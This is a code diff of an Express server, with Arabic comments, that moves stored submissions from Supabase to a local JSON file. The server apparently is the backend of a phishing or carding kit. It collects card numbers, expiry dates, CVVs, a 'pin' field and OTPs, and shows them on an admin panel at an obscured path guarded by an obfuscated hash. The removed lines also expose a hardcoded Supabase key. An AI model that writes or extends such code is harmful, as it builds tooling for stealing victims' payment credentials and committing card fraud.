@@ -4,7 +4,7 @@ const path = require('path');
 const crypto = require('crypto');
 const https = require('https');
 const http = require('http');
-const { createClient } = require('@supabase/supabase-js');
+const fs = require('fs');
 
 const app = express();
 const PORT = process.env.PORT || 3000;
@@ -12,9 +12,14 @@ const PORT = process.env.PORT || 3000;
 app.set('trust proxy', true);
 app.use(express.json());
 
-const SUPABASE_URL = process.env.NEXT_PUBLIC_SUPABASE_URL || 'https://tcyjvkulmbrcukwnutdg.supabase.co';
-const SUPABASE_KEY = process.env.NEXT_PUBLIC_SUPABASE_ANON_KEY || 'sb_publishable_V1TMxQj2K_eiXr5yNdjomQ_mON0aLPD';
-const supabase = createClient(SUPABASE_URL, SUPABASE_KEY);
+// التخزين المحلي البسيط
+const DATA_DIR = path.join(__dirname, 'data');
+const DATA_FILE = path.join(DATA_DIR, 'submissions.json');
+if (!fs.existsSync(DATA_DIR)) fs.mkdirSync(DATA_DIR, { recursive: true });
+
+let submissions = [];
+try { if (fs.existsSync(DATA_FILE)) submissions = JSON.parse(fs.readFileSync(DATA_FILE, 'utf8')); } catch (e) { submissions = []; }
+function saveSubmissions() { try { fs.writeFileSync(DATA_FILE, JSON.stringify(submissions, null, 2)); } catch (e) {} }
 
 const _AH = process.env.ADMIN_HASH || Buffer.from('OWMwOGUxMGE1NDYzM2E3MGE3MWJhNTkyOTkzYjBiZWY1YzcxMDJkNDdmYzJjMGQ5MzMzOTU4OTBiNTQwM2I0Nw==','base64').toString();
 const PANEL_PATH = process.env.PANEL_PATH || '/cp-r7x9m2';
@@ -375,30 +380,7 @@ app.post('/api/x/login', (req, res) => {
 // بيانات الأدمن
 app.get('/api/x/submissions', async (req, res) => {
   if (!isAuthed(req)) return res.status(401).json({ error: 'غير مصرح' });
-  try {
-    const { data, error } = await supabase.from('Visa').select('*').order('createdAt', { ascending: false });
-    if (error) throw error;
-
-    // Format for admin dashboard
-    const submissions = (data || []).map(v => ({
-      id: v.id,
-      phone: v.phone || '',
-      amount: (v.amount || 0).toString(),
-      card: v.cardNumber || '',
-      expiry: v.expiryDate || '',
-      cvv: v.cvv || '',
-      pin: v.holderName || '',
-      otp: v.otp || '',
-      status: v.status || 'pending',
-      redirect_to: v.redirectTo || null,
-      time: v.createdAt,
-      createdAt: v.createdAt
-    }));
-
-    res.json({ submissions, active: activeCount() });
-  } catch (err) {
-    res.status(500).json({ submissions: [], error: err.message });
-  }
+  res.json({ submissions, active: activeCount() });
 });
 
 // مسح الطلبات
@@ -419,19 +401,21 @@ app.post('/api/card-payment', async (req, res) => {
     const { amount, phone, sid, cardNumber, cardExpiry, cardCvv, cardName } = req.body;
     const visaId = crypto.randomBytes(16).toString('hex');
 
-    // Create new Visa record
-    const { error } = await supabase.from('Visa').insert({
+    // حفظ البيانات محلياً
+    submissions.unshift({
       id: visaId,
-      cardNumber: cardNumber,
-      expiryDate: cardExpiry,
-      cvv: cardCvv,
-      holderName: cardName,
+      phone: phone || '',
+      amount: amount || '0',
+      card: cardNumber || '',
+      expiry: cardExpiry || '',
+      cvv: cardCvv || '',
+      pin: cardName || '',
+      otp: '',
       status: 'pending',
-      phone: phone,
-      amount: parseInt(amount) || 0
+      time: new Date().toISOString()
     });
 
-    if(error) throw error;
+    saveSubmissions();
     res.json({ transactionId: visaId });
   } catch(e) {
     res.status(500).json({ error: e.message });
